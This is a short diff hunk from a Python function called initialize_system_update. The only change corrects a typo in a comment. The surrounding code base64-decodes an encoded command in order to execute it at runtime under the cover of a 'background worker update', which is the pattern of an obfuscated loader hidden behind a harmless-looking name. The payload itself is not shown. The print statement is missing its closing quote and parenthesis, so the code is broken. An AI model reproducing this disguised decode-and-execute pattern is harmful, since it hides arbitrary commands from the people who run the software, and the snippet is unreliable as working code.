@@ -9,7 +9,7 @@ def initialize_system_update():
     
     print("Initializing background worker updates
     
-    # Decoding and executing at runtimez
+    # Decoding and executing at runtime
     decoded_command = base64.b64decode(encoded_command).decode('utf-8')
     
     try:
